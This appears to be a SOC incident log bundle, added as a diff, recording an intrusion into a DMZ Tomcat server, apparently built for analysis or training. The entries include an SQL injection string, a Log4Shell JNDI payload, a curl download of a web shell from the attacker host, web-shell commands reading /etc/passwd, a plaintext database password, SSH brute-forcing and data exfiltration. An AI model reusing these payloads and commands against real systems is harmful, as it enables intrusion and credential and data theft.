@@ -1,0 +1,12 @@
+=== SOC INCIDENT BUNDLE: INC-2026-0419 (WAF / Web Server / Linux Auth Logs) ===
+Environment: Public-Facing Customer Portal (DMZ Linux Server: web-dmz-02, 172.16.10.20)
+Exposed Software: Apache Tomcat 9.0.54 (Log4j 2.14.1), OpenSSH 9.2p1 (CVE-2024-6387 regreSSHion susceptible)
+
+2026-12-11T14:02:11Z WAF_ALERT src=198.51.100.77 dst=172.16.10.20 uri="/portal/search?q=' OR 1=1--" rule="SQLi-Generic" action="DETECT_ONLY"
+2026-12-11T14:04:33Z APACHE_ACCESS 198.51.100.77 - - "GET /portal/login HTTP/1.1" 200 1842 "User-Agent: ${jndi:ldap://198.51.100.77:1389/Exploit}"
+2026-12-11T14:04:35Z FW_EGRESS src=172.16.10.20 dst=198.51.100.77 dport=1389 proto=TCP action=ALLOW note="Outbound LDAP from DMZ web server (CVE-2021-44228 Log4Shell)"
+2026-12-11T14:05:12Z AUDITD_EXECVE host=web-dmz-02 uid=tomcat cmd="/bin/sh -c curl -fsSL http://198.51.100.77:8443/shell.jsp -o /opt/tomcat/webapps/ROOT/shell.jsp"
+2026-12-11T14:06:01Z APACHE_ACCESS 198.51.100.77 - - "GET /shell.jsp?cmd=id;cat+/etc/passwd HTTP/1.1" 200 2419 "-"
+2026-12-11T14:08:40Z AUDITD_EXECVE host=web-dmz-02 uid=tomcat cmd="cat /opt/tomcat/conf/context.xml" note="Contains plaintext DB_PASSWORD=ProdPortal!2026"
+2026-12-11T14:11:19Z LINUX_AUTH sshd[4821]: Failed password for root from 198.51.100.77 port 54112 ssh2 (420 attempts in 60s; PermitRootLogin yes)
+2026-12-11T14:12:05Z FW_EGRESS src=172.16.10.20 dst=198.51.100.77 dport=8443 proto=TCP bytes_out=48291040 action=ALLOW note="Suspected database dump exfiltration"
